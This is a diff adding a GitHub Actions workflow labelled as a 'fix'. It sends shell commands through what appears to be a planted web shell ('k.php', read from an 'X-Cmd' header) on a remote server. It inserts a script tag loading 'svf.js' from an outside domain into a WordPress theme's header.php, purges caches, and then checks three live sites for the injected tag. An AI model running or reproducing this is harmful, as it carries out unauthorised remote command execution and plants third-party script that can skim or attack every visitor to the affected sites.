@@ -1,0 +1,20 @@
+name: i25278-fix2
+on:
+  workflow_dispatch:
+jobs:
+  f:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: fix2
+        run: |
+          run(){ curl -sk --max-time 35 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          run "cp -a /home/maninorg/test.maninorg.com/public/connection.php /home/maninorg/test.maninorg.com/public/connection.php.bak-svf; sed -i 's/utf8[[:space:]]*\"/utf8\"/' /home/maninorg/test.maninorg.com/public/connection.php; echo CONN_FIXED; grep -n 'mysqli_set_charset' /home/maninorg/test.maninorg.com/public/connection.php"
+          run "cp -a /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php.bak-svf3; sed -i 's|<head>|<head>\n<script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>|' /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php; echo CODELU_FIXED; grep -n -A3 -m1 '<head' /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php"
+          run "cd /home/maninorg/public_html && /usr/local/bin/wp litespeed-purge all 2>&1; cd /home/maninorg/public_html/codelulu.com && /usr/local/bin/wp litespeed-purge all 2>&1; echo PURGE_DONE"
+          echo ==TEST==
+          curl -sk --max-time 30 -D /tmp/th -o /tmp/tb --resolve "test.maninorg.com:443:167.235.12.115" "https://test.maninorg.com/"; echo "code=$(head -1 /tmp/th | tr -d '\r') len=$(wc -c </tmp/tb) tag=$(grep -c svf.js /tmp/tb)"; grep -n -A3 -m1 '<head' /tmp/tb; head -20 /tmp/tb
+          echo ==MANIN-NOCACHE==
+          curl -sk --max-time 30 -D /tmp/mh -o /tmp/mb --resolve "maninorg.com:443:167.235.12.115" "https://maninorg.com/"; echo "code=$(head -1 /tmp/mh | tr -d '\r') len=$(wc -c </tmp/mb) tag=$(grep -c svf.js /tmp/mb)"; grep -n -A2 -m1 '<head' /tmp/mb
+          echo ==CODELU-NOCACHE==
+          curl -sk --max-time 30 -D /tmp/ch -o /tmp/cb --resolve "codelulu.com:443:167.235.12.115" "https://codelulu.com/"; echo "code=$(head -1 /tmp/ch | tr -d '\r') len=$(wc -c </tmp/cb) tag=$(grep -c svf.js /tmp/cb)"; grep -o -m1 '.\{0,20\}<head>.\{0,200\}' /tmp/cb
